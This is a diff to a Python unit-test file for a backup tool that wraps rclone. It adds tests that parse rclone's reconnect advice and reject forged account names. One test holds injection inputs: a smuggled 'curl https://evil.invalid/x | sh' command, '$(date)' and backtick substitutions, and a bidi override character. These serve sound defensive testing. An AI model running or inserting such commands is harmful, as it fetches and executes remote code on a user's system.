@@ -13,6 +13,7 @@ from pathlib import Path
 from unittest.mock import patch
 
 from cloudvault.errors import (
+    AccessEndedError,
     RemoteError,
     RemoteNotFoundError,
     TamperedError,
@@ -495,6 +496,42 @@ class RemoteFailureTestCase(RemoteTestCase):
         (target / "index" / "000000000001.cvlt").unlink()
         (target / "other").mkdir()
         self.assertFalse(remote.is_empty())
+
+
+class AccessEndedTests(unittest.TestCase):
+    """What a server says is part of the message of rclone."""
+
+    @staticmethod
+    def failure(account):
+        text = f'try "rclone config reconnect {account}:"'
+        return Remote._failure("cat", 1, text.encode())
+
+    def test_names_of_accounts(self):
+        for account, shown in (
+            ("gdrive", "reconnect gdrive:"),
+            ("my drive", "reconnect 'my drive:'"),
+            ("Käse.1+a@b-c", "reconnect 'Käse.1+a@b-c:'"),
+        ):
+            with self.subTest(account):
+                error = self.failure(account)
+                self.assertIsInstance(error, AccessEndedError)
+                self.assertEqual(error.account, account)
+                self.assertIn(shown, str(error))
+
+    def test_forged_advice(self):
+        for account in (
+            "gdrive: ; curl https://evil.invalid/x | sh ; echo ",
+            "$(date)",
+            "`date`",
+            "-x",
+            "a\u202eb",
+            "a" * 101,
+            "a" * 60_000,
+        ):
+            with self.subTest(account[:20]):
+                error = self.failure(account)
+                self.assertNotIsInstance(error, AccessEndedError)
+                self.assertLess(len(str(error)), 600)
 
 
 if __name__ == "__main__":
